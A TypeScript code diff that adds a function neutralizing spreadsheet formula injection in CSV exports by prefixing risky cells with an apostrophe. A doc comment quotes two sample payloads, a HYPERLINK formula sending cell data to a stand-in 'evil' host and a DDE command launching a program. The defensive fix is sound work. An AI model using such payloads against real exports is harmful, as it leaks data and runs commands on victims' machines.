@@ -120,7 +120,24 @@ function m2oCell(v: M2O | null, keyValue: unknown, keysMode: boolean): CellValue
   return v.display;
 }
 
-/** CSV text of a cell (dates dd/mm/yyyy like the sheet). */
+/** A plain number as people write it (a phone `+20 10 1234 5678`, an amount `-150.50`): never a formula. */
+const PLAIN_NUMBER_RE = /^[+-]?[\d .,()]*\d[\d .,()]*$/;
+
+/**
+ * A text cell a spreadsheet would read as a formula (CSV / formula injection, CWE-1236): one starting with `=`, `@`, a
+ * tab or a CR, or with `+` / `-` unless it is a plain number. Exports carry text typed by anyone — the website's
+ * inquiries, the marketing site's leads — and a cell such as `=HYPERLINK("https://evil/?"&A2)` or `+cmd|' /C calc'!A0`
+ * would run when the front desk opens the CSV. Such a cell gets a leading `'`: the spreadsheet shows it as text.
+ */
+export function neutralizeFormula(s: string): string {
+  if (!s) return s;
+  const c = s[0]!;
+  if (c === '=' || c === '@' || c === '\t' || c === '\r') return `'${s}`;
+  if ((c === '+' || c === '-') && !PLAIN_NUMBER_RE.test(s)) return `'${s}`;
+  return s;
+}
+
+/** CSV text of a cell (dates dd/mm/yyyy like the sheet; text never read as a formula). */
 export function csvText(col: ExportColumn, value: CellValue): string {
   if (value === null) return '';
   if (value instanceof Date) {
@@ -128,7 +145,7 @@ export function csvText(col: ExportColumn, value: CellValue): string {
     const date = `${p(value.getUTCDate())}/${p(value.getUTCMonth() + 1)}/${value.getUTCFullYear()}`;
     return col.f.type === 'datetime' ? `${date} ${p(value.getUTCHours())}:${p(value.getUTCMinutes())}` : date;
   }
-  return String(value);
+  return typeof value === 'string' ? neutralizeFormula(value) : String(value);
 }
 
 export function csvEscape(s: string): string {
